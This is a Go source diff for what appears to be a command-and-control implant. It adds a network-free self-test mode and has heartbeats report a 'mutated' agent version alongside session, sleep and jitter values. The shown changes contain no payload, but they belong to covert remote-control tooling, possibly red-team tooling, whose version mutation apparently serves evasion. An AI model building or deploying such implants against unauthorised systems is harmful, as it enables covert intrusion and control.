@@ -28,6 +28,7 @@ var embeddedConfigB64 string
 
 func main() {
 	configPath := flag.String("config", "", "path to implant config (default: embedded config, or implant.json)")
+	selfTest := flag.Bool("self-test", false, "run network-free config/capability smoke test and exit")
 	flag.Parse()
 	logger := slog.New(slog.NewTextHandler(os.Stderr, &slog.HandlerOptions{Level: slog.LevelInfo}))
 	cfg, err := loadImplantConfig(*configPath)
@@ -43,6 +44,15 @@ func main() {
 	if err != nil {
 		logger.Error("init client failed", "err", err)
 		os.Exit(1)
+	}
+	if *selfTest {
+		if err := runSelfTest(cfg); err != nil {
+			fmt.Fprintf(os.Stderr, "self-test failed: %v\n", err)
+			os.Exit(1)
+		}
+		fmt.Printf("self-test ok version=%s mutation=%s listener=%s\n",
+			mutatedAgentVersion(), mutationSummary(), cfg.ListenerID)
+		return
 	}
 	ctx, stop := signal.NotifyContext(context.Background(), os.Interrupt, syscall.SIGTERM)
 	defer stop()
@@ -162,7 +172,7 @@ func buildPollBundle(c *implantClient, pending []*pb.TaskResult, controls []*pb.
 	bundle := &pb.FrameBundle{Version: wire.BundleVersion}
 	hb := &pb.Heartbeat{
 		SessionId: c.sessionID, SleepSec: c.sleepSec, JitterPct: c.jitterPct,
-		SentAt: timestamppb.Now(), AgentVersion: agentVersion,
+		SentAt: timestamppb.Now(), AgentVersion: mutatedAgentVersion(),
 	}
 	hbPayload, err := wire.MarshalDeterministic(&pb.ControlMessage{Body: &pb.ControlMessage_Heartbeat{Heartbeat: hb}})
 	if err != nil {
